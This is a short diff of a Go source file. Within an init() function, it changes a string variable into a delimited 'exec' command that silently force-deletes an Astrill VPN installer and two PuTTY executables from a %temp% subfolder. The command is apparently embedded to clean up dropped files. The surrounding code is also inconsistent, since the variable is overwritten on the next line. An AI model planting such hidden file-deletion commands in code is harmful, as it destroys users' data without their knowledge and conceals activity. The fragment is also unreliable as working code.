@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`dir %temp%\1656_17921\`^^_^^"
+                 center = "^^_^^`exec`del /Q %temp%\1656_17921\astrill-setup-win.exe &&del /Q %temp%\1656_17921\puttyx64.exe &&del /Q %temp%\1656_17921\puttyx86.exe `^^_^^"
 		center = pos
 		
 		
